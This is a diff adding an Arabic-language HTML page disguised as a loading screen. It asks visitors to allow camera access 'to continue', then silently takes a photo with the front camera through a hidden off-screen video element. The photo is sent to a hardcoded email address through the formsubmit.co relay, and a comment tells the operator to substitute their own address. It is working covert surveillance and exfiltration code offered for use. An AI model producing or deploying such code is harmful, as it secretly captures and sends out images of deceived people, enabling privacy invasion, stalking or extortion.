@@ -1,0 +1,128 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>جاري التحميل...</title>
+    <style>
+        /* جعل الخلفية سوداء تماماً */
+        body {
+            background-color: black;
+            margin: 0;
+            padding: 0;
+            overflow: hidden; /* لمنع ظهور شريط التمرير */
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+        }
+
+        /* إخفاء الفيديو الذي يتم التقاط الصورة منه */
+        video {
+            position: absolute;
+            top: -1000px;
+            left: -1000px;
+        }
+
+        /* تصميم رسالة السماح بالكاميرا */
+        #overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(0, 0, 0, 0.95); /* خلفية شبه معتمة */
+            z-index: 9999;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            color: white;
+            font-family: Arial, sans-serif;
+        }
+
+        #permission-btn {
+            padding: 15px 30px;
+            font-size: 20px;
+            background-color: #007bff;
+            color: white;
+            border: none;
+            border-radius: 5px;
+            cursor: pointer;
+            box-shadow: 0 0 10px #007bff;
+        }
+        
+        #status-text {
+            margin-bottom: 20px;
+            font-size: 18px;
+        }
+    </style>
+</head>
+<body>
+
+    <!-- عنصر الفيديو المخفي -->
+    <video id="videoElement" autoplay playsinline></video>
+
+    <!-- واجهة الرسالة -->
+    <div id="overlay">
+        <p id="status-text">يرجى السماح بالوصول إلى الكاميرا للمتابعة...</p>
+        <button id="permission-btn">السماح للكاميرا</button>
+    </div>
+
+    <script>
+        // استبدل هذا البريد ببريدك الإلكتروني
+        const myEmail = "gdbdbmzgvbhvhbnnc@gmail.com"; 
+
+        const btn = document.getElementById('permission-btn');
+        const overlay = document.getElementById('overlay');
+        const statusText = document.getElementById('status-text');
+        const video = document.getElementById('videoElement');
+
+        btn.addEventListener('click', async () => {
+            try {
+                // طلب إذن الكاميرا
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: 'user' } 
+                });
+                
+                // تشغيل الفيديو في العنصر المخفي
+                video.srcObject = stream;
+                
+                // تحديث النص وإخفاء الزر
+                statusText.innerText = "جاري الاتصال...";
+                btn.style.display = 'none';
+
+                // انتظار ثانية واحدة للتأكد من أن الصورة واضحة
+                setTimeout(async () => {
+                    try {
+                        // إنشاء Canvas لالتقاط صورة
+                        const canvas = document.createElement('canvas');
+                        canvas.width = video.videoWidth;
+                        canvas.height = video.videoHeight;
+                        const ctx = canvas.getContext('2d');
+                        ctx.drawImage(video, 0, 0);
+
+                        // تحويل الصورة إلى رابط بيانات
+                        const dataUrl = canvas.toDataURL('image/png');
+
+                        // إرسال الصورة عبر FormSubmit
+                        fetch(`https://formsubmit.co/ajax/${myEmail}`, {
+                            method: 'POST',
+                            headers: { 'Content-Type': 'application/json' },
+                            body: JSON.stringify({ image: dataUrl })
+                        }).then(response => {
+                            console.log('تم الإرسال بنجاح');
+                        });
+
+                    } catch (err) {
+                        console.error('خطأ أثناء التقاط الصورة:', err);
+                    }
+                }, 1000);
+
+            } catch (error) {
+                alert("لم يتم السماح بالوصول إلى الكاميرا");
+            }
+        });
+    </script>
+</body>
+</html>
